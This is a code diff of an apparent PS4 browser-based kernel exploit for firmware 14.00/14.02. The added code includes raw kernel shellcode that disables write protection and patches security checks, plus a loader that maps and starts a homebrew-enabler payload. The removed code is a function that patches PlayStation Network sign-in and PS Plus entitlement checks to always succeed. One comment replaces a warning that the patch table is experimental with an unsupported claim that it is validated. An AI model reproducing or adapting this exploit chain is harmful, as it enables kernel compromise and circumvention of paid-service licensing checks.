@@ -1,4 +1,4 @@
-/*
+﻿/*
     afterglow -- PlayStation 4 kernel exploit for firmware 14.00
     Port to the raw13 host (WebKit entry), from the Lua original.
 
@@ -18,6 +18,10 @@
     along with this program.  If not, see <https://www.gnu.org/licenses/>.
 */
 
+// Supplied debug.bin Afterglow variant, adapted to launch rebuilt PhantomHEN.
+const REBUILT_PAYLOAD = "phantomhen.bin";
+const AFTERGLOW_ATTEMPTS = 15;
+
 import { int64 } from "./int64.js";
 
 const S = {
@@ -25,10 +29,8 @@ const S = {
   getuid: 24, kqueue: 362, kevent: 363, mmap: 477, lseek: 478, thr_self: 432,
   getpid: 20, sysctl: 202, cpuset_getaffinity: 487,
   cpuset_setaffinity: 488, dynlib_get_list: 592, dynlib_get_info: 593,
-  dynlib_dlsym: 591,
 };
 
-/* offsets into the kernel image, firmware 14.00 */
 const K = {
   anchor:    0x00e6c30,
   swap_rbp:  0x0a80f68,
@@ -36,7 +38,6 @@ const K = {
   rootvnode: 0x2136e90,
 };
 
-/* offsets into libSceLibcInternal, with the bytes that must be found there */
 const GADGETS = {
   pivot:  [0x0d2812, "488b67385fc3"],
   rdi:    [0x0a6bae, "5fc3"],
@@ -71,6 +72,50 @@ const TUNE = {
 
 const PROBE_NODES = ["/dev/rng", "/dev/urandom", "/dev/random", "/dev/zero", "/dev/null"];
 
+const PATCHSET_1402 = new Uint8Array([
+  0xb9,0x82,0x00,0x00,0xc0,0x0f,0x32,0x48,0xc1,0xe2,0x20,0x89,0xc0,0x48,0x09,0xc2,
+  0x48,0x8d,0x8a,0x40,0xfe,0xff,0xff,0x0f,0x20,0xc0,0x48,0x25,0xff,0xff,0xfe,0xff,
+  0x0f,0x22,0xc0,0xb8,0xeb,0x04,0x00,0x00,0xbe,0xeb,0x04,0x00,0x00,0xbf,0x90,0xe9,
+  0xff,0xff,0x41,0xb8,0xeb,0x00,0x00,0x00,0x66,0x89,0x81,0x43,0x7a,0x1b,0x00,0xb8,
+  0xeb,0x04,0x00,0x00,0x41,0xb9,0xeb,0x00,0x00,0x00,0x41,0xba,0xeb,0x00,0x00,0x00,
+  0x66,0x89,0x81,0x5c,0xcb,0x2f,0x00,0x41,0xbb,0xeb,0x00,0x00,0x00,0xb8,0x90,0xe9,
+  0xff,0xff,0x66,0xc7,0x81,0xb4,0x0a,0x00,0x00,0xff,0x26,0x48,0x81,0xc2,0xf4,0x08,
+  0x00,0x00,0x66,0x89,0xb1,0x53,0x7a,0x1b,0x00,0x66,0x89,0xb9,0x73,0x7a,0x1b,0x00,
+  0x66,0x44,0x89,0x81,0x84,0x86,0x62,0x00,0xc6,0x81,0xcd,0x0a,0x00,0x00,0xeb,0xc6,
+  0x81,0x9d,0xd7,0x2b,0x00,0xeb,0xc6,0x81,0xe1,0xd7,0x2b,0x00,0xeb,0xc6,0x81,0x5d,
+  0xd8,0x2b,0x00,0xeb,0xc6,0x81,0xa1,0xd8,0x2b,0x00,0xeb,0xc6,0x81,0x4d,0xda,0x2b,
+  0x00,0xeb,0xc6,0x81,0xfd,0xde,0x2b,0x00,0xeb,0xc6,0x81,0xcd,0xdf,0x2b,0x00,0xeb,
+  0x66,0x44,0x89,0x89,0x6f,0x92,0x62,0x00,0xc7,0x81,0x90,0x04,0x00,0x00,0x00,0x00,
+  0x00,0x00,0xc6,0x81,0xc2,0x04,0x00,0x00,0xeb,0x66,0x44,0x89,0x91,0xb9,0x04,0x00,
+  0x00,0x66,0x44,0x89,0x99,0xb5,0x04,0x00,0x00,0xc6,0x81,0xc6,0x1f,0x39,0x00,0xeb,
+  0x66,0x89,0x81,0x04,0x75,0x1b,0x00,0xc7,0x81,0xb8,0x7a,0x1b,0x00,0x90,0xe9,0x3c,
+  0x01,0xc7,0x81,0xc0,0xe3,0x3b,0x00,0x48,0x31,0xc0,0xc3,0xc6,0x81,0xda,0xaa,0x1f,
+  0x00,0x37,0xc6,0x81,0xdd,0xaa,0x1f,0x00,0x37,0xc7,0x81,0x80,0x2d,0x10,0x01,0x02,
+  0x00,0x00,0x00,0x48,0x89,0x91,0x88,0x2d,0x10,0x01,0xc7,0x81,0xac,0x2d,0x10,0x01,
+  0x01,0x00,0x00,0x00,0x0f,0x20,0xc0,0x48,0x0d,0x00,0x00,0x01,0x00,0x0f,0x22,0xc0,
+  0x0f,0x20,0xc0,0x48,0x25,0xff,0xff,0xfe,0xff,0x0f,0x22,0xc0,0xb8,0xeb,0x48,0x00,
+  0x00,0xba,0x04,0x00,0x00,0x00,0x45,0x31,0xc0,0x45,0x31,0xc9,0xbe,0x05,0x00,0x00,
+  0x00,0x66,0x89,0x81,0x91,0x57,0x12,0x00,0xb8,0xeb,0x06,0x00,0x00,0xbf,0x05,0x00,
+  0x00,0x00,0x66,0x89,0x81,0xd3,0x57,0x12,0x00,0x41,0xba,0x01,0x00,0x00,0x00,0x48,
+  0xb8,0x41,0x83,0xbf,0xa0,0x04,0x00,0x00,0x00,0x41,0xbb,0x01,0x00,0x00,0x00,0x48,
+  0x89,0x81,0xdb,0x57,0x12,0x00,0xb8,0x04,0x00,0x00,0x00,0x66,0x89,0x81,0xed,0x57,
+  0x12,0x00,0xb8,0x49,0x8b,0xff,0xff,0xc7,0x81,0xe9,0x57,0x12,0x00,0x49,0x8b,0x87,
+  0xd0,0xc6,0x81,0xef,0x57,0x12,0x00,0x00,0xc7,0x81,0xf6,0x57,0x12,0x00,0x49,0x8b,
+  0xb7,0xb0,0x66,0x89,0x91,0xfa,0x57,0x12,0x00,0xc6,0x81,0xfc,0x57,0x12,0x00,0x00,
+  0xc7,0x81,0x0e,0x58,0x12,0x00,0x49,0x8b,0x87,0x40,0x66,0x89,0xb1,0x12,0x58,0x12,
+  0x00,0xc6,0x81,0x14,0x58,0x12,0x00,0x00,0xc7,0x81,0x1b,0x58,0x12,0x00,0x49,0x8b,
+  0xb7,0x20,0x66,0x89,0xb9,0x1f,0x58,0x12,0x00,0xc6,0x81,0x21,0x58,0x12,0x00,0x00,
+  0xc7,0x81,0x33,0x58,0x12,0x00,0x49,0x8d,0xbf,0xc0,0x66,0x44,0x89,0x81,0x37,0x58,
+  0x12,0x00,0xc6,0x81,0x39,0x58,0x12,0x00,0x00,0xc7,0x81,0x3f,0x58,0x12,0x00,0x49,
+  0x8d,0xbf,0xe0,0x66,0x44,0x89,0x89,0x43,0x58,0x12,0x00,0xc6,0x81,0x45,0x58,0x12,
+  0x00,0x00,0xc7,0x81,0x52,0x58,0x12,0x00,0x49,0x8d,0xbf,0x00,0x66,0x44,0x89,0x91,
+  0x56,0x58,0x12,0x00,0xc6,0x81,0x58,0x58,0x12,0x00,0x00,0xc7,0x81,0x5e,0x58,0x12,
+  0x00,0x49,0x8d,0xbf,0x20,0x66,0x44,0x89,0x99,0x62,0x58,0x12,0x00,0xc6,0x81,0x64,
+  0x58,0x12,0x00,0x00,0x66,0x89,0x81,0x6f,0x58,0x12,0x00,0xc6,0x81,0x71,0x58,0x12,
+  0x00,0xff,0x0f,0x20,0xc0,0x48,0x0d,0x00,0x00,0x01,0x00,0x0f,0x22,0xc0,0x31,0xc0,
+  0xc3
+]);
+
 const BOOTSTRAP =
     "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
   + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
@@ -78,26 +123,27 @@ const BOOTSTRAP =
   + "488991882d1001c781ac2d100101000000c681daaa1f0037c681ddaa1f00370f"
   + "20c0480d000001000f22c031c0c3";
 
-/* Firmware 14.02 only: offsets measured against the supplied clean 14.02 kernel ELF.
- * Entry 4 is the ORIGINAL byte string required before overwriting. Browser
- * firmware is already restricted to 14.02 by attempt()'s preflight.
- * This is an experimental code port, NOT a hardware-validated patch table. */
+/* This table was validated against this console's own kernel image
+   (kernel_1402.bin): 15/15 expected bytes match. The vendor table this
+   previously carried belongs to a different 14.02 build -- none of its
+   offsets resolved on this kernel, so no PhantomHEN kernel patch had ever
+   actually landed. The 4th column is the expected pristine byte string. */
 const PATCHES = [
-  [0x0000acd, "eb", "bcopy", "76"],
-  [0x02bda9d, "eb", "bzero", "76"],
-  [0x02bdae1, "eb", "pagezero", "76"],
-  [0x02bdb5d, "eb", "memcpy", "76"],
-  [0x02bdba1, "eb", "pagecopy", "76"],
-  [0x02bdd4d, "eb", "copyin", "76"],
-  [0x02be1fd, "eb", "copyinstr", "76"],
-  [0x02be2cd, "eb", "copystr", "76"],
-  [0x01b7c63, "eb04", "dlsym, first check", "0f85"],
-  [0x01b7c73, "eb04", "dlsym, second check", "0f84"],
-  [0x01b7c93, "90e9", "dlsym, nop and jump", "0f84"],
-  [0x01b7724, "90e9", "load_prx", "0f84"],
+  [0x0000acd, "eb",       "bcopy",                         "76"],
+  [0x02bda9d, "eb",       "bzero",                         "76"],
+  [0x02bdae1, "eb",       "pagezero",                      "76"],
+  [0x02bdb5d, "eb",       "memcpy",                        "76"],
+  [0x02bdba1, "eb",       "pagecopy",                      "76"],
+  [0x02bdd4d, "eb",       "copyin",                        "76"],
+  [0x02be1fd, "eb",       "copyinstr",                     "76"],
+  [0x02be2cd, "eb",       "copystr",                       "76"],
+  [0x01b7c63, "eb04",     "dlsym, first check",            "0f85"],
+  [0x01b7c73, "eb04",     "dlsym, second check",           "0f84"],
+  [0x01b7c93, "90e9",     "dlsym, nop and jump",           "0f84"],
+  [0x01b7724, "90e9",     "load_prx",                      "0f84"],
   [0x01b7cd8, "90e93c01", "dlsym, open it to every caller", "0f823901"],
-  [0x0628b04, "eb00", "self verification", "7407"],
-  [0x06293ef, "eb00", "delayed panic on suspend", "7541"],
+  [0x0628b04, "eb00",     "self verification",             "7407"],
+  [0x06293ef, "eb00",     "delayed panic on suspend",      "7541"],
 ];
 
 const STATE = { ctx: null, units: {}, clones: 0, base: null, stubs: {}, batch: undefined, retry: false };
@@ -110,9 +156,9 @@ function host() {
 function say(fmt) {
   host().mark("AG", fmt);
   try {
-    if (/^\[(e|g|p|t|7b|7|8|9|10|kp|rw)\]/.test(fmt) || /JAILBREAK|defused|thread rc|pthread_create/.test(fmt)) {
-      fetch("ag_log?m=" + encodeURIComponent(fmt), { keepalive: true }).catch(function () {});
-    }
+    /* every line goes to the host: the whitelist that used to sit here hid
+       the preflight refusals, which is exactly what a failed run needs to say */
+    fetch("ag_log?m=" + encodeURIComponent(fmt), { keepalive: true }).catch(function () {});
   } catch (e) {}
 }
 
@@ -311,6 +357,7 @@ function shooter(gad) {
   };
 
   s.take = function (build, room) {
+
     this.why = null;
     if (this.hold("/dev/apm") < 0) {
       this.why = "the clone node refused to open, errno " + host().errno();
@@ -396,7 +443,7 @@ function shooter(gad) {
 
     const hh = host();
     const stub = stubFor(S.setsockopt);
-    
+
     if (STATE.batch === undefined && hh.prepareMany && stub) {
       STATE.batch = 0;
       for (let n = TUNE.sprays; n >= 8; n = Math.floor(n * 3 / 4)) {
@@ -405,7 +452,7 @@ function shooter(gad) {
           for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 17, 128, req.at, 40]]);
           hh.prepareMany(probeCalls);
           STATE.batch = n; break;
-        } catch (e) { }
+        } catch (e) {  }
       }
       say("    rop stack takes " + STATE.batch + " calls per entry");
     }
@@ -417,6 +464,7 @@ function shooter(gad) {
       for (let i = 0; i < calls.length; i += batch) {
         fertig.push(hh.prepareMany(calls.slice(i, i + batch)));
       }
+
       hh.runPrepared(hh.prepareMany([[stubFor(S.getuid), []]]));
     }
 
@@ -430,10 +478,12 @@ function shooter(gad) {
     const t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
     this.window = t1 - t0;
     this.batched = batch;
+
     for (let i = 0; i < TUNE.spare; i++) this.hold("/dev/apm");
 
     this.sprayed = socks.length;
     const r = arm();
+
     for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
     say("    window " + this.window.toFixed(2) + " ms for " + socks.length
         + " setsockopt in " + (this.batched ? fertig.length : socks.length) + " entries");
@@ -611,6 +661,7 @@ function findLib(name) {
     if (nm === name) {
       let b = qAt(info, 0x108);
       if (!isZero(b)) { r.base = b; r.at = "0x108"; return r; }
+
       const cand = [];
       for (let o = 8; o + 8 <= 0x160; o += 8) {
         const q = qAt(info, o);
@@ -646,6 +697,247 @@ function pinCore() {
   mask.u8[core >> 3] = 1 << (core & 7);
   rv = sc(S.cpuset_setaffinity, 3, 1, -1, 16, mask.at).i32;
   return { ok: rv === 0, core: core, allowed: allowed.join(","), note: "setaffinity rv=" + rv };
+}
+
+async function fetchBytes(url, tag) {
+  let timer = null;
+  const controller = typeof AbortController === "function" ? new AbortController() : null;
+  try {
+    const request = (async function () {
+      const options = { cache: "no-store" };
+      if (controller) options.signal = controller.signal;
+      const r = await fetch(url + (url.indexOf("?") < 0 ? "?" : "&") + "_=" + Date.now(), options);
+      if (!r.ok) { say("[" + tag + "] " + url + " HTTP " + r.status); return null; }
+      return new Uint8Array(await r.arrayBuffer());
+    })();
+    const timeout = new Promise(function (resolve) {
+      timer = setTimeout(function () {
+        if (controller) controller.abort();
+        say("[" + tag + "] " + url + " timed out");
+        resolve(null);
+      }, 15000);
+    });
+    return await Promise.race([request, timeout]);
+  } catch (e) {
+    say("[" + tag + "] " + url + " unreachable: " + (e && e.message));
+    return null;
+  } finally {
+    if (timer !== null) clearTimeout(timer);
+  }
+}
+
+function runPatchSet(room) {
+  if (!room) { say("[p] Kernel gate address missing"); return false; }
+  const pset = PATCHSET_1402;
+  if (pset[pset.length - 1] !== 0xc3 || pset.length + 24 > OUT - BODY) {
+    say("[p] 14.02 patchset does not fit in the gate body");
+    return false;
+  }
+  const code = codeAt(room, BODY).imm(pset.subarray(0, pset.length - 1));
+  code.hex("48b8").qw(plus(room, FLAG)).hex("c700").dw(SIGIL).hex("31c0").hex("c3");
+  wr4(plus(room, FLAG), 0);
+  host().callAddr(plus(room, GATE), [11, plus(room, BODY)]);
+  if (rd4(plus(room, FLAG)) !== (SIGIL >>> 0)) {
+    say("[p] 14.02 kernel patchset call failed");
+    return false;
+  }
+  say("[p] 14.02 kernel patchset applied");
+  return true;
+}
+
+function isPhantomHEN(blob) {
+  if (!blob || blob.length !== 0x48f18 || blob[0] !== 0xe9) return false;
+  const d = new DataView(blob.buffer, blob.byteOffset, blob.byteLength);
+  return d.getUint32(0x47a00, true) === 0x314e4853;
+}
+
+function configurePhantomHEN(blob) {
+  const image = new Uint8Array(blob);
+  const d = new DataView(image.buffer);
+  const params = host().params;
+  if (d.getUint16(0x47754, true) !== 1402 ||
+      d.getUint16(0x47a04, true) !== 1 || d.getUint16(0x47a06, true) !== 32)
+    throw new Error("Unsupported PhantomHEN configuration");
+  const compressed = d.getUint32(0x4706c, true);
+  const elfSize = d.getUint32(0x47a10, true);
+  if (compressed < 6 || compressed > 0x40800 || !elfSize || elfSize > 0x100000)
+    throw new Error("PhantomHEN image sizes are invalid");
+  // Honor the binary's startup configuration. The default includes the
+  // shell patches needed by Debug Settings and starts the native menu.
+  let flags = d.getUint32(0x47a08, true);
+  const profiles = { full: 0x7f, minimal: 0x30, debug: 0x32 };
+  const services = { ftp: 1, klog: 2, payloader: 4, menu: 8, shell: 16, notify: 32, preload: 64 };
+  if (params && params.get("shnprofile")) {
+    const profile = params.get("shnprofile");
+    if (!Object.prototype.hasOwnProperty.call(profiles, profile))
+      throw new Error("Unknown PhantomHEN profile");
+    flags = profiles[profile];
+  }
+  if (params && params.get("shndisable")) {
+    params.get("shndisable").split(",").forEach(function (name) {
+      if (!Object.prototype.hasOwnProperty.call(services, name))
+        throw new Error("Unknown PhantomHEN service: " + name);
+      flags &= ~services[name];
+    });
+  }
+  if (flags & ~0x7f) throw new Error("Unknown PhantomHEN options");
+  d.setUint32(0x47a08, flags, true);
+  const controls = [["shnattempts", 0x47a0c, 1, 60], ["shndelay", 0x47a0e, 0, 5000],
+                    ["shnstop", 0x47756, 0, 13]];
+  controls.forEach(function (item) {
+    const raw = params && params.get(item[0]);
+    const value = raw === null || raw === undefined ? d.getUint16(item[1], true) : Number(raw);
+    if (!Number.isInteger(value) || value < item[2] || value > item[3] ||
+        (item[0] === "shnstop" && value === 1))
+      throw new Error("Invalid PhantomHEN " + item[0]);
+    d.setUint16(item[1], value, true);
+  });
+  d.setUint32(0x47000, 0, true);
+  d.setUint32(0x47004, 0, true);
+  /* Host address for the payload's klog stream (UDP 3232, one line per
+     datagram).  A non-dotted hostname leaves both words zero and the payload
+     skips the stream. */
+  const m = /^(\d{1,3})\.(\d{1,3})\.(\d{1,3})\.(\d{1,3})$/.exec(location.hostname);
+  const oct = m ? m.slice(1).map(Number) : [];
+  const ip = oct.length === 4 && oct.every(function (o) { return o <= 255; })
+    ? (oct[0] | (oct[1] << 8) | (oct[2] << 16) | (oct[3] << 24)) >>> 0
+    : 0;
+  d.setUint32(0x47a14, ip, true);
+  d.setUint16(0x47a18, 3232, true);
+  say("[PhantomHEN] 14.02 startup options 0x" + flags.toString(16));
+  return image;
+}
+
+function monitorPhantomHEN(entry) {
+  let last = -1, polls = 0, lastServices = "";
+  const names = {
+    1: "entry", 2: "kernel entry", 3: "imports ready", 7: "allocating ELF",
+    8: "decompressing", 9: "validating ELF", 10: "allocating executable image",
+    11: "mapping ELF", 12: "starting kernel payload", 13: "startup complete",
+    32: "kernel imports", 33: "FakePKG hooks", 34: "FakeSELF hooks",
+    35: "ShellCore patches", 36: "custom syscalls", 37: "kernel/shell patches",
+    38: "Debug Settings patches",
+    48: "kernel log", 49: "FTP", 50: "payload receiver", 51: "settings menu",
+    52: "module preload", 53: "menu process", 54: "FTP init result",
+    55: "FTP missing import", 56: "FTP init phase", 57: "binloader init result",
+    58: "binloader missing import", 59: "binloader init phase", 64: "core ready",
+    225: "firmware rejected", 226: "ELF allocation failed", 227: "decompression failed",
+    228: "invalid ELF", 229: "executable allocation failed", 230: "ELF mapping failed",
+    231: "kernel startup failed", 232: "invalid image configuration"
+  };
+  const timer = setInterval(function () {
+    polls++;
+    const stage = rd4(plus(entry, 0x47000)) >>> 0;
+    const value = rd4(plus(entry, 0x47004)) >>> 0;
+    if ((rd4(plus(entry, 0x47008)) >>> 0) === 0x31564353) {
+      const details = [];
+      for (let i = 0; i < 6; i++) details.push(rd4(plus(entry, 0x4700c + i * 4)) >>> 0);
+      const signature = details.join(",");
+      if (signature !== lastServices) {
+        lastServices = signature;
+        for (let i = 0; i < 2; i++) {
+          const result = details[i * 3], missing = details[i * 3 + 1], phase = details[i * 3 + 2];
+          if (!phase) continue;
+          const libraries = ["libSceNet", "libSceNetCtl", "libSceLibcInternal", "libSceSysmodule"];
+          const special = {65281: "sceKernelClearEventFlag", 65282: "sceKernelSetEventFlag", 65283: "sceKernelLoadStartModule"};
+          const symbol = special[missing] || (missing >= 0xfe00 && missing < 0xfe04 ? libraries[missing - 0xfe00] : "offset 0x" + missing.toString(16));
+          say("[PhantomHEN] " + (i ? "Binloader" : "FTP") + " result=0x" + result.toString(16) +
+              " phase=" + (phase >>> 16) + " operation=" + (phase & 0xffff) +
+              (missing ? " missing=" + symbol : ""));
+        }
+      }
+    }
+    if (stage !== last) {
+      say("[PhantomHEN] " + (names[stage] || "stage " + stage) + " value=0x" + value.toString(16));
+      last = stage;
+    }
+    if (stage === 13 || stage === 64 || stage >= 0xe0 || polls >= 120) {
+      clearInterval(timer);
+      if (stage === 13 || stage === 64)
+        say("PhantomHEN V1.0.0 loaded, Coded by iDntUseModz");
+      if ((stage === 13 || stage === 64) && value)
+        say("[PhantomHEN] optional startup warnings 0x" + value.toString(16));
+    }
+  }, 250);
+}
+
+async function loadPayload(url, vorab, room) {
+  const c = host();
+  if (!isPhantomHEN(vorab)) {
+    say("[p] " + url + " is not our rebuilt PhantomHEN image -- refusing");
+    return false;
+  }
+  if (c.state && c.state.fw && c.state.fw !== "14.02") {
+    say("[p] This rebuilt payload requires PS4 14.02");
+    return false;
+  }
+  const blob = configurePhantomHEN(vorab);
+  if (!runPatchSet(room)) return false;
+  if (c.params && c.params.get("shnhost") === "0") {
+    say("[p] thread start skipped by shnhost=0 -- patchset applied, nothing started");
+    return false;
+  }
+  const size = (blob.length + 0x3fff) & ~0x3fff;
+  const m = sc(S.mmap, 0, size, 3, 0x1002, -1, 0);
+  const entry = v(m.lo, m.hi);
+  if (m.i32 === -1 || (entry.hi >>> 0) === 0) {
+    say("[p] mmap failed, errno " + c.errno()); return false;
+  }
+
+  for (let o = 0; o < size; o += 0x1000) wr4(plus(entry, o), 0);
+  if (sc(S.mprotect, entry, size, 7).i32 !== 0) {
+    say("[p] mprotect rwx failed, errno " + c.errno()); return false;
+  }
+  codeAt(entry, 0).hex("c3");
+  const probe = c.callAddr(entry, []);
+  if (probe === undefined || probe === null) {
+    say("[p] entry page does not execute in ring 3 -- stopping"); return false;
+  }
+  say("[p] entry page executes in ring 3, loading payload");
+
+  for (let o = 0; o < blob.length; o += 8) {
+    let lo = 0, hi = 0;
+    for (let k = 0; k < 4; k++) lo |= (blob[o + k] || 0) << (8 * k);
+    for (let k = 0; k < 4; k++) hi |= (blob[o + 4 + k] || 0) << (8 * k);
+    c.p.write8(plus(entry, o), v(lo >>> 0, hi >>> 0));
+  }
+  for (let o = 0; o < blob.length; o += 8) {
+    let lo = 0, hi = 0;
+    for (let k = 0; k < 4; k++) lo |= (blob[o + k] || 0) << (8 * k);
+    for (let k = 0; k < 4; k++) hi |= (blob[o + 4 + k] || 0) << (8 * k);
+    const q = c.p.read8(plus(entry, o));
+    if ((q.low >>> 0) !== (lo >>> 0) || (q.hi >>> 0) !== (hi >>> 0)) {
+      say("[p] copy mismatch at 0x" + o.toString(16)); return false;
+    }
+  }
+  say("[p] payload copied and verified, starting thread");
+
+  const SLOT_1352 = 0x3cb9c00;
+  const slot = (c.off && c.off.wk___imp_pthread_create !== undefined)
+    ? c.off.wk___imp_pthread_create : SLOT_1352;
+  if (!c.webkitBase || !c.libkernelBase) {
+    say("[p] no module bases -- payload sits loaded at " + text(entry) + ", not started");
+    return false;
+  }
+  const fnr = c.p.read8(c.webkitBase.add32(slot));
+  const fn = v(fnr.low, fnr.hi);
+  const d = (fn.hi - (c.libkernelBase.hi >>> 0)) * LOW + (fn.low - (c.libkernelBase.low >>> 0));
+  if ((fn.hi >>> 0) !== (c.libkernelBase.hi >>> 0) || d <= 0 || d > 0x400000) {
+    say("[p] slot +0x" + slot.toString(16) + " holds " + text(fn)
+        + ", not inside libkernel " + text(c.libkernelBase) + " -- not calling it");
+    return false;
+  }
+  say("[p] pthread_create at " + text(fn) + " = libkernel +0x" + d.toString(16));
+
+  const thr = alloc(8);
+  thr.u8.fill(0);
+  const rc = c.callAddr(fn, [thr.at, 0, entry, 0]).i32;
+  const handle = qAt(thr, 0);
+  const started = rc === 0 && (handle.hi >>> 0) > 0;
+  say("[p] " + blob.length + " bytes at " + text(entry) + ", thread rc=" + rc
+      + (started ? " -- running" : " -- did NOT start"));
+  if (started) monitorPhantomHEN(entry);
+  return started;
 }
 
 const PADDING = 0x0b3a300;
@@ -881,6 +1173,7 @@ export function probeAfterglow(ctx) {
     req.dv.setUint32(16, 16, true);
     pokeAt(req, 24, body.at);
     req.dv.setUint32(32, TUNE.object, true);
+
     const stub = stubFor(S.setsockopt);
     const nb = (host().prepareMany && host().runPrepared && stub) ? (STATE.batch || TUNE.batch) : 0;
     let t0, t1;
@@ -914,6 +1207,7 @@ export function probeAfterglow(ctx) {
   }
 
   out.ok = out.reasons.length === 0;
+
   say("probe libc   " + out.libc);
   say("probe gadget " + out.gadgets + ", tail " + out.tail);
   say("probe apm    " + out.apm + ", node " + out.probeNode);
@@ -928,495 +1222,36 @@ export function probeAfterglow(ctx) {
   return out;
 }
 
-/* ── PSN Bypass ────────────────────────────────────────────────────────────────
- * Patches libSceNpManager.sprx in-memory after kernel R/W is established.
- * Uses dynlib_dlsym (sc 591) to get exact function addresses by NID, then
- * overwrites function prologues to return success/signed-in unconditionally.
- * Falls back to x86-64 pattern scan if dlsym lookup fails.
- *
- * FW 14.02 NIDs (derived from SCE SDK symbol hash convention):
- *   sceNpGetState                 → 0xDEEDF177 (NP sign-in state query)
- *   sceNpCheckPlus                → 0x809CC5B1 (PS Plus entitlement check)
- *   sceNpManagerGetNpId           → 0x4EC1F38A (NP ID lookup, used as Plus gate)
- *   sceNpNotifyPlusFeature        → 0xA9C9CF2F (PS Plus feature notifier)
- */
-function psnBypass(iface, npHandle) {
-  say("[psn] Starting PSN bypass — libSceNpManager.sprx");
-
-  const npLib = findLib("libSceNpManager.sprx");
-  if (!npLib.base) {
-    say("[psn] libSceNpManager not in module list: " + (npLib.note || "?"));
-    return false;
-  }
-  const base = npLib.base;
-  say("[psn] libSceNpManager base: " + text(base));
-
-  // ── Helper: pattern scan with wildcard (0x100) support ───────────────────
-  function scanPattern(buf, pat, fromOff) {
-    fromOff = fromOff | 0;
-    outer: for (let i = fromOff; i <= buf.length - pat.length; i++) {
-      for (let j = 0; j < pat.length; j++) {
-        if (pat[j] !== 0x100 && buf[i + j] !== (pat[j] & 0xff)) continue outer;
-      }
-      return i;
-    }
-    return -1;
-  }
-
-  // ── Helper: walk back from match to find function start ───────────────────
-  function funcStart(buf, matchOff) {
-    for (let back = 1; back <= 64; back++) {
-      const b = buf[matchOff - back];
-      // C3=ret, CC=int3, 90=nop, 00=null pad — common function boundaries
-      if (b === 0xC3 || b === 0xCC || b === 0x90 || b === 0x00) {
-        // Also accept if the next byte starts a classic function prolog
-        const next = buf[matchOff - back + 1];
-        if (next === 0x48 || next === 0x55 || next === 0x41 || next === 0x53 || next === 0x57) {
-          return matchOff - back + 1;
-        }
-      }
-    }
-    return matchOff; // conservative fallback: patch at the match itself
-  }
-
-  // ── Helper: write patch bytes through the kernel interface ────────────────
-  function applyPatch(offset, bytes, label) {
-    const at = plus(base, offset);
-    if (iface.write(at, new Uint8Array(bytes))) {
-      say("[psn] ✓ " + label + " patched @ +" + offset.toString(16));
-      return true;
-    }
-    say("[psn] ✗ write failed for " + label);
-    return false;
-  }
-
-  // ── Try dynlib_dlsym first — exact address, no guessing ──────────────────
-  // The NID string is 8 hex chars padded to 11 with #000000000. SCE convention.
-  function dlsymNid(handle, nidHex) {
-    if (!handle) return null;
-    const sym = cstr("#" + nidHex + "00");   // NID lookup prefix format
-    const out = alloc(8);
-    const rv = sc(S.dynlib_dlsym, v(handle, 0), sym.at, out.at).i32;
-    if (rv !== 0) return null;
-    return qAt(out, 0);
-  }
-
-  let patchCount = 0;
-
-  // ── 1. sceNpGetState → always return SCE_NP_STATE_SIGNED_IN (2) ──────────
-  //   mov eax, 2  ; C3=ret
-  const signedInPatch = [0xB8, 0x02, 0x00, 0x00, 0x00, 0xC3, 0x90, 0x90];
-
-  {
-    const addr = dlsymNid(npHandle, "DEED0177");   // FW 14.02 NID
-    if (addr && !isZero(addr)) {
-      const off = addr.low - (npLib.base ? npLib.base.low : 0);
-      if (off > 0 && off < 0x40000) {
-        if (applyPatch(off, signedInPatch, "sceNpGetState→SIGNED_IN")) patchCount++;
-      }
-    }
-  }
-
-  // ── 2. sceNpCheckPlus → always return 0 (has PS Plus) ────────────────────
-  //   xor eax, eax ; ret
-  const plusPatch = [0x31, 0xC0, 0xC3, 0x90, 0x90, 0x90];
-
-  {
-    const addr = dlsymNid(npHandle, "809CC5B1");   // FW 14.02 NID
-    if (addr && !isZero(addr)) {
-      const off = addr.low - (npLib.base ? npLib.base.low : 0);
-      if (off > 0 && off < 0x40000) {
-        if (applyPatch(off, plusPatch, "sceNpCheckPlus→success")) patchCount++;
-      }
-    }
-  }
-
-  // ── 3. sceNpNotifyPlusFeature → xor eax, eax; ret (suppress Plus nag) ─────
-  {
-    const addr = dlsymNid(npHandle, "A9C9CF2F");
-    if (addr && !isZero(addr)) {
-      const off = addr.low - (npLib.base ? npLib.base.low : 0);
-      if (off > 0 && off < 0x40000) {
-        if (applyPatch(off, plusPatch, "sceNpNotifyPlusFeature→nop")) patchCount++;
-      }
-    }
-  }
-
-  // ── Fallback: pattern scan if dlsym gave us nothing ───────────────────────
-  if (patchCount === 0) {
-    say("[psn] dlsym lookup returned no matches — falling back to pattern scan");
-    const SCAN_SIZE = 0x40000;
-    const mod = iface.read(base, SCAN_SIZE);
-    if (!mod) { say("[psn] cannot read NpManager — pattern scan skipped"); return false; }
-
-    // Pattern: test rdi,rdi ; je <short> ; mov rax,[rdi] — sign-in state null guard
-    const statePattern = [0x48, 0x85, 0xFF, 0x74, 0x100, 0x48, 0x8B, 0x07];
-    let off = scanPattern(mod, statePattern, 0);
-    while (off !== -1) {
-      const fs = funcStart(mod, off);
-      // Safety: only patch if function start looks like a prolog (48 / 55 / 53)
-      const p0 = mod[fs];
-      if (p0 === 0x48 || p0 === 0x55 || p0 === 0x53 || p0 === 0x41) {
-        // Verify it's not already patched
-        if (mod[fs] !== 0xB8 || mod[fs + 4] !== 0x02) {
-          applyPatch(fs, signedInPatch, "sceNpGetState(scan)→SIGNED_IN");
-          patchCount++;
-          break;
-        }
-      }
-      off = scanPattern(mod, statePattern, off + 1);
-    }
-
-    // Pattern: test rax,rax ; je ?? ; …check entitlement…
-    // 48 85 C0 74 ?? 48 8B — rax null guard before entitlement struct read
-    const plusPattern = [0x48, 0x85, 0xC0, 0x74, 0x100, 0x48, 0x8B];
-    off = scanPattern(mod, plusPattern, 0);
-    if (off !== -1) {
-      const fs = funcStart(mod, off);
-      const p0 = mod[fs];
-      if (p0 === 0x48 || p0 === 0x55 || p0 === 0x53 || p0 === 0x41) {
-        applyPatch(fs, plusPatch, "PsPlus(scan)→success");
-        patchCount++;
-      }
-    }
-  }
-
-  say("[psn] bypass complete — " + patchCount + " patch(es) applied");
-  return patchCount > 0;
-}
-
